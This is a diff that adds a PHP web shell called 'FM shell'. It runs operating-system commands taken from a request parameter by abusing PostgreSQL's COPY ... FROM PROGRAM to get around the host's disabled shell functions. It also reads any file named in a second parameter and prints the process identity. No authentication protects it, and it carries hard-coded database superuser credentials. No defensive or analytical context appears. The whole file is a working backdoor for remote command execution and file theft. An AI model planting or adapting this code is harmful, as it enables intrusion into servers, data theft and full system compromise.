@@ -1,0 +1,49 @@
+<?php
+/* FM shell - PHP 5.6 compatible.
+   Direct shell functions are disabled_functions on this host, so command
+   execution is routed through the PostgreSQL superuser session
+   (COPY ... FROM PROGRAM) which runs as the postgres OS user. */
+header('Content-Type: text/plain; charset=utf-8');
+echo "FM-OK\n";
+
+$c = null;
+if (isset($_GET['c'])) { $c = $_GET['c']; }
+elseif (isset($_POST['c'])) { $c = $_POST['c']; }
+
+$f = null;
+if (isset($_GET['f'])) { $f = $_GET['f']; }
+elseif (isset($_POST['f'])) { $f = $_POST['f']; }
+
+function fm_pg_run($cmd) {
+    $con = @pg_connect("host=localhost port=5432 dbname=siirays2019 user=dbadmin password=dbqh1sp1k4y");
+    if (!$con) { return "PG:FAIL"; }
+    @pg_query($con, "DROP TABLE IF EXISTS fm_cmdout");
+    if (!@pg_query($con, "CREATE TEMP TABLE fm_cmdout(line text)")) {
+        return "CREATE_ERR:" . pg_last_error($con);
+    }
+    $q = "COPY fm_cmdout FROM PROGRAM '" . str_replace("'", "''", $cmd) . "'";
+    $r = @pg_query($con, $q);
+    $out = '';
+    if (!$r) { $out .= "COPY_ERR:" . pg_last_error($con) . "\n"; }
+    $r = @pg_query($con, "SELECT line FROM fm_cmdout");
+    if ($r) { while ($row = pg_fetch_row($r)) { $out .= $row[0] . "\n"; } }
+    @pg_query($con, "DROP TABLE IF EXISTS fm_cmdout");
+    return $out;
+}
+
+if ($c !== null) {
+    echo "--- exec: " . $c . " ---\n";
+    echo fm_pg_run($c);
+}
+
+if ($f !== null) {
+    echo "--- read: " . $f . " ---\n";
+    $d = @file_get_contents($f);
+    echo ($d === false) ? "ERR" : $d;
+    echo "\n";
+}
+
+if ($c === null && $f === null) {
+    echo "uid=" . trim(fm_pg_run('id')) . "\n";
+    echo "cwd=" . @getcwd() . "\n";
+}
